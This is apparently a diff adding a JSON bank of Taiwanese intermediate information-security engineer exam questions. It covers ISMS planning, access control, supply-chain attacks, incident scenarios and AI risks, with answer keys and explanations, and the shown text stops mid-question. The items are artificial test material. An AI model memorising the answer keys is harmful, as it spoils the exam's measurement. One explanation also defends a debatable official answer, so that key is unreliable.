@@ -1,0 +1,2538 @@
+{
+  "description": "115年度第2次中級資訊安全工程師能力鑑定試題 - 科目1:資訊安全規劃實務；115年度第2次中級資訊安全工程師能力鑑定試題 - 科目2:資訊安全防護實務",
+  "questionGroups": [
+    {
+      "groupKey": "intermediate_資訊安全規劃實務_115-2_1",
+      "contentText": "「A 金融科技」是一家提供 SaaS 服務的支付公司，已通過 ISO 27001:2022 認證。為因應 2025 年的業務擴張，公司決定將核心交易系統從地端遷移至公有雲環境，並計畫引入生成式 AI 優化客戶客服系統。然而，近期供應鏈攻擊頻傳，且歐盟 GDPR 與國內《個資法》對於 AI 自動化決策的規範日益嚴格。資安長要求資安工程團隊重新檢視現有的資訊安全管理系統（ISMS），確保在導入新技術的同時，維持合規性並有效控管風險。",
+      "imageIds": [
+        "g_intermediate_115-2_規劃_1_1"
+      ]
+    },
+    {
+      "groupKey": "intermediate_資訊安全規劃實務_115-2_2",
+      "contentText": "「飛遜科技股份有限公司」目前正進行一項大規模的內部網路架構調整。為了因應企業數位轉型並強化整體資安防禦能力，資安團隊必須針對新一代的內部網路環境、系統存取、密碼管理與人員權限進行全面的重新規劃與防護升級。調整範圍涵蓋了資訊機房、核心資通系統、資安防護設備以及網路監控設備。",
+      "imageIds": [
+        "g_intermediate_115-2_規劃_2_1"
+      ]
+    },
+    {
+      "groupKey": "intermediate_資訊安全規劃實務_115-2_3",
+      "contentText": "一家知名電子商務公司採用全自動化的 CI/CD 流水線發佈應用程式。某日，開發團隊引入一個開源 npm 套件處理日期格式。然而，該套件維護者帳號遭駭，駭客上傳包含惡意挖礦程式的新版本（v2.0.1）。CI/CD 流水線在自動建置（Build）過程中拉取了此惡意版本，並成功通過基本單元測試，最終部署到生產環境 Kubernetes 叢集中。數小時後，雲端帳單暴增，且系統回應變慢。",
+      "imageIds": [
+        "g_intermediate_115-2_規劃_3_1"
+      ]
+    },
+    {
+      "groupKey": "intermediate_資訊安全規劃實務_115-2_4",
+      "contentText": "「第一等電商行銷公司」目前正進行一項大規模的內部組織架構與資訊設備之調整變更。由於本次調整範圍涵蓋了擴大行銷分析部門，並導入 AI 服務進行網路行銷數據的分析與應用，過程中也大幅度的更新了包含資訊機房、核心資通系統、網路設備等資訊資產。公司的資安團隊必須在架構與變更前，針對整體基礎設施進行全面的資產價值鑑別、風險評鑑與處理之評估事宜，作為後續配置資安防護預算與應變計畫的依據。",
+      "imageIds": [
+        "g_intermediate_115-2_規劃_4_1"
+      ]
+    },
+    {
+      "groupKey": "intermediate_資訊安全規劃實務_115-2_5",
+      "contentText": "AI 運算的使用是目前全球發展的趨勢，在運用上包含雲端 AI 運算、API、自建落地 AI 運算環境等，各有不同的優勢與缺點，在資訊安全面向亦伴隨著風險接觸面而有不同的風險產生與處置方式。A 公司透過上述綜合之 AI 運算模式提供線上客服及數據服務，請試著幫忙回答以下風險管理問題。",
+      "imageIds": [
+        "g_intermediate_115-2_規劃_5_1"
+      ]
+    },
+    {
+      "groupKey": "intermediate_資訊安全防護實務_115-2_1",
+      "contentText": "某平台遭攻擊者入侵，攻擊者在容器映像檔儲存庫中污染基礎映像檔，受感染的容器被部署運行並出現加密貨幣挖礦等異常對外連線，平台資安應變經理須緊急恢復服務、清除受感染容器並強化防護架構。",
+      "imageIds": []
+    },
+    {
+      "groupKey": "intermediate_資訊安全防護實務_115-2_2",
+      "contentText": "某組織的 AI 服務疑似發生資料外洩，SOC 收到警訊，顯示單一 API 權杖在六分鐘內取走三萬七千筆以上的 Embedding、查詢的識別碼連續遞增，流量走 HTTPS 且無異常封包，GPU 負載正常。應變小組須判斷攻擊行為並採取應變動作。",
+      "imageIds": []
+    },
+    {
+      "groupKey": "intermediate_資訊安全防護實務_115-2_3",
+      "contentText": "工控環境的隔離網段中截獲非典型流量，工作站向 PLC 發送 Function Code 90（0x5A）指令；環境主要使用 Schneider Electric 的 Modbus 設備，正常維運僅有讀寫類 Function Code（3、4、6、16）。攻擊者已控制一台與機械手臂連接、運行嵌入式 Windows 7 的 HMI，維運團隊須在不影響生產下鑑識應變，並強化 Level 3（製造運營層）與 Level 4（企業辦公層）之間的邊界防護。",
+      "imageIds": []
+    },
+    {
+      "groupKey": "intermediate_資訊安全防護實務_115-2_4",
+      "contentText": "某主機事件中，使用者開啟 Word 文件後 WINWORD.EXE 觸發 PowerShell，再啟動 rundll32.exe 載入可疑 DLL，後續出現 regsvr32.exe 對外連線（TCP/443，連往 cdn-update-check[.]com）；使用者暫存目錄中有名為 update.dat 的檔案，其 PE Header 顯示為 DLL，內含 Mozilla/5.0、POST /api/v2/checkin 及程序注入、反除錯、持久化與網路通訊相關字串；Event ID 7045 顯示建立了 WinUpdateSvc 服務（建立於 09:12:46）；malfind 顯示 rundll32.exe 與 regsvr32.exe 存在 PAGE_EXECUTE_READWRITE 記憶體區段。",
+      "imageIds": []
+    },
+    {
+      "groupKey": "intermediate_資訊安全防護實務_115-2_5",
+      "contentText": "某晶圓代工廠的 API 金鑰與 GDSII 簽章憑證被硬編碼（hard coded）於版控庫；跨國設計協作入口網站的 REST API 存在驗證繞過／越權存取（IDOR）弱點，僅在執行期顯現；同時面臨以 AI 生成、植入於 RTL 階段、潛伏觸發的硬體木馬新型複合威脅。",
+      "imageIds": []
+    }
+  ],
+  "questions": [
+    {
+      "id": "q_intermediate_115-2_o_1",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某關鍵基礎設施提供者（CIP）在進行 ISO/IEC 27001:2022 轉版時，針對新增的「威脅情資（Threat Intelligence）」控制項進行規劃。在滿足《資通安全管理法》要求的前提下，下列何種做法最能體現該控制項的實務價值？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "建立專屬情資資料庫，要求所有維運人員每日手動比對惡意網址"
+        },
+        {
+          "id": "opt_b",
+          "text": "將收集到的威脅情資整合至現有的防火牆與端點防禦系統，實現自動化阻斷"
+        },
+        {
+          "id": "opt_c",
+          "text": "定期下載國家資安資訊分享與分析中心（N-ISAC）的警訊通報並存檔備查"
+        },
+        {
+          "id": "opt_d",
+          "text": "委託第三方顧問公司每年產出一次全球資安威脅趨勢報告，呈報至資安委員會"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "ISO/IEC 27002 控制 5.7 要求威脅情資須能採取行動，將指標整合至防火牆與端點防禦自動阻斷，才把情資轉化為實際防護；僅存檔或年度報告未落實因應。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_2",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "在建立資訊安全管理系統（ISMS）的有效性指標（KPI）時，資安架構師正針對「零信任架構（ZTA）」的導入成效進行設計。考量到「身分鑑別繞過（Authentication Bypass）」，下列何項最能反映組織在面對身份攻擊時的真實防禦有效性？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "每年進行資安意識訓練的員工總時數"
+        },
+        {
+          "id": "opt_b",
+          "text": "「平均偵測時間（MTTD）」與「平均應變時間（MTTR）」在身份威脅偵測與反應（ITDR）情境下的變動趨勢"
+        },
+        {
+          "id": "opt_c",
+          "text": "每月封鎖的惡意 IP 數量與防火牆攔截率之總和"
+        },
+        {
+          "id": "opt_d",
+          "text": "組織內達成多因子驗證（MFA）部署的伺服器百分比"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "官方答案為 D：MFA 是抵禦身分攻擊的核心控制，其部署覆蓋率可量化零信任身分防護的落實程度。訓練時數與封鎖 IP 數與身分防禦的關聯較間接。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_3",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "企業正在導入 ISO 27017 雲端服務資訊安全控制指引。資安團隊在設計雲端控制措施時，發現不同服務模式（IaaS/PaaS/SaaS）的權責不清是最大風險來源。為了確保供應鏈安全與法規遵循的有效性，下列何項行動被視為設計所有雲端安全控制措施的邏輯前提與基礎？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "直接採用雲端供應商提供的 SOC 2 Type II 或 ISO 27001 證書，並將其視為完全免除內部風險評估責任的依據"
+        },
+        {
+          "id": "opt_b",
+          "text": "在服務級別協議（SLA）中強制要求擁有對雲端資料中心進行無預警實地實體稽核（On-site Physical Audit）的權利"
+        },
+        {
+          "id": "opt_c",
+          "text": "依據所選用的服務模式（IaaS/PaaS/SaaS），詳細釐清並對照雙方的「責任分擔模型（Shared Responsibility Model）」，識別企業端應負責的控制剩餘風險"
+        },
+        {
+          "id": "opt_d",
+          "text": "基於法規遵循考量，制定策略完全禁止任何含有個人可識別資訊（PII）的資料上傳至公有雲，以消除資料主權風險"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "雲端安全設計的前提是先依服務模式釐清責任分擔，確認企業端仍須負責的控制與剩餘風險；供應商證書不能免除自身風險評估責任。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_4",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "一個完整的供應鏈風險管理計畫，不僅僅是要求供應商填寫一份安全問卷。下列哪些措施能顯著提升第三方風險管理的有效性？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "在合約中明確訂定詳細的資訊安全責任、稽核權利與事件通報要求"
+        },
+        {
+          "id": "opt_b",
+          "text": "完全信任大型或知名的供應商，並豁免其安全審查流程"
+        },
+        {
+          "id": "opt_c",
+          "text": "要求所有供應商提供其完整的軟體物料清單（Software Bill of Materials, SBOM）"
+        },
+        {
+          "id": "opt_d",
+          "text": "定期利用外部攻擊面管理（EASM）工具，主動掃描和評估供應商的對外安全狀態"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "合約責任與稽核權、SBOM 透明度、EASM 主動曝險評估皆為第三方風險管理的有效措施；知名供應商仍可能遭供應鏈攻擊，不可豁免審查。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_5",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】情境如附圖所示。在導入生成式 AI 客服系統的規劃階段（Plan），依據 ISO 27001:2022 條款 6.1.2（資訊安全風險評鑑）之要求，下列何項作為最符合風險導向的邏輯順序？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "立即購買 AI 資安防護軟體，並強制所有開發人員安裝以確保開發環境安全"
+        },
+        {
+          "id": "opt_b",
+          "text": "識別導入 AI 可能帶來的資產弱點與威脅，評估其對機密性、完整性及可用性的潛在衝擊，再決定處置選項"
+        },
+        {
+          "id": "opt_c",
+          "text": "直接修訂「適用性聲明書（SoA）」，將所有與 AI 相關的控制措施列為排除項目"
+        },
+        {
+          "id": "opt_d",
+          "text": "先完成 AI 系統的程式碼開發，待上線前再進行滲透測試以驗證安全性"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "6.1.2 要求先識別與 CIA 喪失相關的風險，再分析、評估，最後才依 6.1.3 選擇處置與控制；先買工具、先改 SoA 或上線前才測試都顛倒順序。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_o_6",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】情境如附圖所示。針對公有雲遷移案，供應商管理是關鍵一環。依據 ISO 27001:2022 附錄 A 控制措施 5.23（使用雲端服務之資訊安全），在與雲端服務提供者（CSP）簽訂合約時，下列何項策略最能展現「責任分擔模型」的實務應用？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "確認 CSP 擁有效的 ISO 27001 證書，即可免除我方對雲端組態設定的稽核責任"
+        },
+        {
+          "id": "opt_b",
+          "text": "為了節省成本，直接採用 CSP 提供的預設合約，不進行任何額外的資安條款增補或審閱"
+        },
+        {
+          "id": "opt_c",
+          "text": "於合約中明確定義雙方的資安責任邊界，並要求 CSP 提供預設的安全組態功能及定期的第三方稽核報告"
+        },
+        {
+          "id": "opt_d",
+          "text": "要求 CSP 對所有資安事件負完全責任，包括客戶端應用程式的漏洞修補與權限設定"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "責任分擔的核心是在合約中劃清雙方邊界，客戶仍負責組態、權限與應用修補；以第三方稽核報告取得對 CSP 控制的保證。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_o_7",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 1】情境如附圖所示。情境中提到公司將使用 AI 分析客戶交易資料。若行銷部門希望將舊有的歷史交易資料用於訓練 AI 模型以進行精準行銷，依據隱私保護原則與合規要求，下列何項建議最為適當？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "在官方網站更新隱私權政策，聲明公司有權使用歷史資料，即具有法律回溯效力"
+        },
+        {
+          "id": "opt_b",
+          "text": "資料存放在公司內部伺服器，屬內部利用，無需進行任何處理即可直接投入訓練"
+        },
+        {
+          "id": "opt_c",
+          "text": "將客戶姓名的欄位進行遮蔽（Masking），即可視為非個資並自由使用於任何目的"
+        },
+        {
+          "id": "opt_d",
+          "text": "確認原始蒐集目的之同意範圍，若不符則需進行去識別化（De-identification）至無法回溯特定個人，或重新取得當事人同意"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "個資利用須符合蒐集目的與同意範圍，目的外利用應去識別化至無法回溯個人或重新取得同意；僅遮蔽姓名仍可能再識別。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_o_8",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 1】情境如附圖所示。面對 2025 年日益猖獗的供應鏈勒索軟體攻擊，為了強化 ISMS 的韌性並符合 ISO 27001:2022 新增控制措施的精神，下列哪些技術或管理措施應納入優先實施計畫？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "建立威脅情資（Threat Intelligence）機制，收集並分析與金融產業相關的供應鏈攻擊手法（TTPs）"
+        },
+        {
+          "id": "opt_b",
+          "text": "導入資料外洩防護（DLP）與資料遮罩技術，確保即便系統遭入侵，敏感受保護資料（PII）仍受保護"
+        },
+        {
+          "id": "opt_c",
+          "text": "針對 ICT 供應鏈實施嚴格的變更管理，要求供應商在軟體更新前提供軟體物料清單（SBOM）以檢視潛在漏洞"
+        },
+        {
+          "id": "opt_d",
+          "text": "禁止所有雲服務供應商透過遠端連線進行維護，一律要求現場作業"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_b",
+        "opt_c"
+      ],
+      "explanation": "威脅情資、DLP/遮罩與 SBOM 變更管理分別對應偵測、資料保護與供應鏈透明度；全面禁止遠端維護不切實際且非必要。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "1"
+    },
+    {
+      "id": "q_intermediate_115-2_o_9",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "如附圖所示。某公司人資部門建立了一個線上系統，提供部門主管審核新進員工之個人資料與合約內容。為了避免資料外洩，該系統之存取控制需求設計如附圖所示。請問依據該系統之需求，最適合採用下列哪一種存取控制機制？\n\n附圖所列需求：\n1. 每位主管只能存取自己所屬部門員工之資料\n2. 系統管理員定義了「部門主管」與「人資專員」兩種角色，各自擁有不同權限，使用者需被指派角色後才能操作\n3. 若主管調任至其他部門，系統將自動移除原有角色，並重新賦予新角色以反映新職務權限\n4. 主管無法自行更改權限或轉讓給其他員工",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "角色式存取控制（Role-Based Access Control, RBAC）"
+        },
+        {
+          "id": "opt_b",
+          "text": "自由選定存取控制（Discretionary Access Control, DAC）"
+        },
+        {
+          "id": "opt_c",
+          "text": "強制存取控制（Mandatory Access Control, MAC）"
+        },
+        {
+          "id": "opt_d",
+          "text": "階層式存取控制（Hierarchical Access Control）"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "權限依「部門主管」「人資專員」等角色指派、隨職務異動調整，且使用者不能自行轉讓，正是 RBAC 的特徵；DAC 允許擁有者自行授權，與需求不符。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_10",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "面對混合雲環境下的特權帳號管理（PAM）挑戰，為減少攻擊面並落實「最小權限原則」，針對雲端管理員的高權限存取需求，下列何項機制最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "導入即時存取機制，管理員需經申請核可後，動態賦予具時效性的臨時權限，任務結束後自動回收"
+        },
+        {
+          "id": "opt_b",
+          "text": "共用一組最高權限的 Root 帳號，將密碼拆分由兩人保管，僅在緊急事故時組合使用"
+        },
+        {
+          "id": "opt_c",
+          "text": "為每位管理員建立獨立且永久有效的雲端 IAM Admin 帳號，並啟用多因子驗證（MFA）"
+        },
+        {
+          "id": "opt_d",
+          "text": "限制管理員僅能透過公司內部的特定 IP 位址登入雲端控制台，不需額外限制權限範圍"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "Just-in-Time 即時存取讓特權僅在核可的短時間內存在並自動回收，最能落實最小權限並縮小攻擊面；永久管理員權限風險最高。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_11",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某家大型企業正進行數位轉型，計畫將核心客戶資料移轉至雲端環境，並重新規劃內部網路的存取控制架構。資安團隊在設計「存取控制模型」與「網路存取控制（NAC）」架構時，考量到縱深防禦與職務區隔原則，針對敏感資產的存取權限管理，下列何種規劃方案在實務操作與風險控管上表現最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "實施去中心化的身分驗證架構，讓各部門主管自行管理資源的存取權限，並透過每季一次的權限稽核，確保職務區隔原則受到落實"
+        },
+        {
+          "id": "opt_b",
+          "text": "採行嚴格的強制存取控制（MAC）模型，將所有員工的角色權限固定於資料庫，並限制任何非 IT 管理員身分者進行網路連線，以消除人為權限操作風險"
+        },
+        {
+          "id": "opt_c",
+          "text": "導入基於屬性的存取控制（ABAC）模型，結合動態 NAC 驗證機制，根據使用者的角色、裝置合規性與存取時間等變數，動態決策授權範圍"
+        },
+        {
+          "id": "opt_d",
+          "text": "建立以角色為基礎的存取控制（RBAC）模型，並將所有網路連線請求強制導向黑名單過濾機制，確保已知的高風險惡意 IP 與 MAC 位址無法進入核心區域"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "ABAC 結合角色、裝置合規與時間等脈絡動態授權，配合 NAC 驗證，兼顧縱深防禦與職務區隔，較靜態模型更適合雲端與行動存取。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_12",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "在當前的地緣政治背景下，國家級駭客組織針對特定企業的網路攻擊日益頻繁。企業為了應對此類高階威脅，應採取下列哪些準備措施？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "將所有伺服器重新命名為與功能相關的代號"
+        },
+        {
+          "id": "opt_b",
+          "text": "要求配置威脅獵捕（Threat Hunting）團隊，每位資安人員皆須具備威脅獵捕相關專業"
+        },
+        {
+          "id": "opt_c",
+          "text": "積極訂閱並整合高品質的威脅情資（Threat Intelligence）饋送"
+        },
+        {
+          "id": "opt_d",
+          "text": "制定並演練針對破壞性攻擊（如資料清除 Wiper）的災難恢復計畫"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "高品質威脅情資與破壞性攻擊的災難恢復演練是應對國家級威脅的實質準備；伺服器改名無防護效果，要求全員具備獵捕專業亦不切實際。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_13",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】情境如附圖所示，在這次大規模的內部網路架構調整中，為了防止維運人員濫用權限，團隊計畫在管理流程中實施內部控制。下列哪一項措施最能符合此安全管理原則？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "由網路維運主管提出並執行設備設定變更，完成後再依變更申請內容自行確認設定結果與紀錄完整性"
+        },
+        {
+          "id": "opt_b",
+          "text": "由維護工程師先依作業需求完成設備設定，之後由別組高階主管覆核作業程序，並以覆核紀錄作為變更核准依據"
+        },
+        {
+          "id": "opt_c",
+          "text": "由維護工程師使用共用特權帳號執行核准變更，再透過登入來源位址、操作時間及設備日誌追蹤執行責任"
+        },
+        {
+          "id": "opt_d",
+          "text": "由維護工程師依核准的變更申請執行系統設定，變更內容的審查與核准則由未參與執行的權責角色負責"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "職務區隔要求變更的申請、核准與執行由不同角色分擔，執行者不得自行核准或確認自己的變更，以防濫權與舞弊。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_o_14",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】情境如附圖所示，配合內部網路架構調整，「飛遜科技股份有限公司」在部署新的資安防護設備與機房規劃時，導入了多層次防護的觀念。在防範外部駭客或未授權人員惡意存取核心資通系統的情境下，下列哪一個組合最無法展現此安全架構的做法？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "定期辦理社交工程防範演練、系統回復與災難復原演練，確保系統在遇到重大災害時能順利回復正常運作"
+        },
+        {
+          "id": "opt_b",
+          "text": "在企業網路邊界部署次世代防火牆，各分公司透過 VPN 建立加密連線，並配置備援防火牆與雙線路提升邊界服務可用性"
+        },
+        {
+          "id": "opt_c",
+          "text": "資訊機房實施門禁並採雙因子管制、網路實施網路隔離、伺服器端安裝端點回應系統，並對核心系統內的敏感資料進行加密"
+        },
+        {
+          "id": "opt_d",
+          "text": "將核心系統委由具完善門禁與監控機制的機房業者代管，並以業者的實體安全措施及營運稽核結果作為系統存取安全的參考依據之一"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a"
+      ],
+      "explanation": "題目問最無法展現「防範未授權存取」的多層次防護組合：演練屬人員與復原面，未直接形成邊界、實體、網路、端點與資料等存取防護層。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_o_15",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 2】情境如附圖所示，作為內部網路架構調整的核心項目之一，公司計畫在資訊機房與辦公區域實施一套網路准入與設備辨識系統。當設備嘗試連接調整後的核心資通系統或網路監控設備時，該系統會進行身分確認與安全性合規檢查。下列有關此系統的管理實務敘述，何者錯誤？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "系統可以結合 802.1X 協定，對嘗試連網的設備進行身分驗證與授權"
+        },
+        {
+          "id": "opt_b",
+          "text": "系統可整合設備辨識與使用者角色，並能由網路存取控制政策配置其網路區域及核心應用系統內的功能與資料加解密機制"
+        },
+        {
+          "id": "opt_c",
+          "text": "在組織環境下，系統可根據連接設備的角色（如運維人員終端、訪客、網路監控設備）將其動態分派到不同的 VLAN"
+        },
+        {
+          "id": "opt_d",
+          "text": "透過持續監控，系統可以發現原本合規的伺服器或終端在連網後是否轉變為不合規狀態"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "NAC 負責准入驗證、合規檢查與 VLAN 分派，但不能決定應用系統內的功能權限與資料加解密機制，該敘述超出其職責範圍，故錯誤。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_o_16",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 2】情境如附圖所示，在重新設計遠端登入網路監控設備與核心資通系統的存取機制時，團隊決定採用一種能結合「環境因素、主體與客體特徵」的動態權限決策機制，並要求所有管理連線必須進行傳輸加密，同時對資安防護設備的金鑰管理實施嚴格規範。依據上述架構與資安管理實務，下列哪些敘述是正確且合規的？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "動態權限機制應允許系統結合「連線者角色、存取時間、來源 IP、設備安全性合規狀態」等多種條件進行動態綜合決策"
+        },
+        {
+          "id": "opt_b",
+          "text": "管理連線採用 TLS 1.3 時，可將設備憑證的私鑰同步部署至各管理終端，使連線雙方使用相同私鑰完成身分驗證與通道建立"
+        },
+        {
+          "id": "opt_c",
+          "text": "管理連線的加密應採用 TLS 1.3 協定，且資安防護設備內加解密金鑰的產製與儲存，應使用專門的硬體安全模組（HSM）"
+        },
+        {
+          "id": "opt_d",
+          "text": "管理流量可使用 AES-256 保護，並由連線雙方各自使用其公開金鑰執行工作階段資料的加解密，以兼顧傳輸效率與身分驗證"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c"
+      ],
+      "explanation": "ABAC 式動態決策與 TLS 1.3 加 HSM 金鑰保護正確；私鑰不可同步共用，工作階段資料應以對稱金鑰加密而非雙方公鑰直接加解密。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務",
+      "questionGroupId": "2"
+    },
+    {
+      "id": "q_intermediate_115-2_o_17",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "在設計零信任架構（ZTA）時，資安團隊欲強化身分治理與管理。在不影響營運效率的前提下，下列何種授權機制最能滿足「動態最小權限」的設計原則？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "給予所有中階以上主管永久性的管理員權限，以便在緊急狀況下能快速排除系統故障"
+        },
+        {
+          "id": "opt_b",
+          "text": "強制實施基於角色的存取控制（RBAC），並凍結所有角色的權限變更，直到年度審查完成"
+        },
+        {
+          "id": "opt_c",
+          "text": "採用靜態存取控制清單（ACL），明確列出每位員工可存取的 IP 位址與連接埠"
+        },
+        {
+          "id": "opt_d",
+          "text": "基於屬性的存取控制（ABAC），結合即時風險評分與使用者環境脈絡進行授權判斷"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "零信任的動態最小權限需依即時風險與環境脈絡逐次決策，ABAC 正符合；永久權限、凍結變更與靜態 ACL 都無法動態調整。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_18",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某金融科技公司的行動 App 後端採用 RESTful API 架構。近期發生一起攻擊事件，攻擊者透過修改 API 請求中的 ID 參數（如/api/users/123 改為/api/users/456），成功存取了其他用戶的個資。請問此漏洞屬於下列何者？且應在架構上實施何種檢核機制來防禦？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "漏洞：Mass Assignment；對策：在程式碼中明確定義允許接收的參數白名單"
+        },
+        {
+          "id": "opt_b",
+          "text": "漏洞：Broken Object Level Authorization（BOLA）；對策：驗證請求者 ID 與資源擁有者 ID 是否一致"
+        },
+        {
+          "id": "opt_c",
+          "text": "漏洞：Broken Authentication；對策：強制啟用多因子驗證（MFA）"
+        },
+        {
+          "id": "opt_d",
+          "text": "漏洞：Security Misconfiguration；對策：隱藏 API 錯誤訊息並關閉除錯模式"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "改 ID 即可存取他人物件屬物件層級授權失效（BOLA/IDOR），防禦是在伺服器端逐物件驗證請求者對該資源的存取權。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_19",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "某製造企業使用 AI 視覺識別模型進行產品瑕疵偵測，模型由外部供應商交付。資安團隊懷疑供應商在訓練資料中植入資料投毒攻擊（Data Poisoning Attack），導致特定類型瑕疵品被系統性誤判為合格出貨。依據 NIST IR 8596《Cyber AI Profile》（2025 年 12 月），下列哪一項分析最正確地說明此攻擊的特性與應對架構？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "資料投毒屬推論執行階段的對抗性攻擊，應在 AI Agent 輸入介面部署語義過濾器，攔截異常輸入以阻止模型被操控"
+        },
+        {
+          "id": "opt_b",
+          "text": "此攻擊植入於訓練階段，執行期安全掃描無法偵測，應從訓練資料來源管控、完整性驗證及供應商溯源文件三層次防護"
+        },
+        {
+          "id": "opt_c",
+          "text": "資料投毒的影響固著於模型訓練結果，模型部署後其決策邊界已固定，持續的推論行為監控對偵測此類攻擊幫助有限"
+        },
+        {
+          "id": "opt_d",
+          "text": "事後針對訓練資料儲存環境強化實體與邏輯存取控制，限制非授權人員接觸原始資料集，使供應商無法植入惡意訓練樣本"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "資料投毒發生在訓練階段，惡意樣本被學進模型權重，執行期掃描難以偵測，須靠訓練資料來源管控、完整性驗證與供應商溯源防護。",
+      "year": "115-2",
+      "category": "資訊安全規劃實務"
+    },
+    {
+      "id": "q_intermediate_115-2_o_20",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "為了消除密碼相關的攻擊向量（如撞庫攻擊、釣魚），企業擬推動「無密碼登入」。在選擇技術標準與架構時，下列哪些敘述是正確且安全的實務方向？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "採用 FIDO2/WebAuthn 標準，利用公開金鑰加密機制取代共用密碼"
+        },
+        {
+          "id": "opt_b",
